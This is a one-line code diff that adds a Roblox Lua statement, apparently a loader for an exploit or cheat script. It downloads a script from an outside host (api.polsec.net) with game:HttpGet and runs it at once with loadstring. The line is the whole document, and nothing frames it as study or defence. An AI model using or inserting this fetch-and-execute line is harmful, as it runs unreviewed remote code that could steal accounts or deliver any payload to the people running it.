@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.polsec.net/loader/66559f69199b6b8f/c617c71c9bdbeca8", true))()
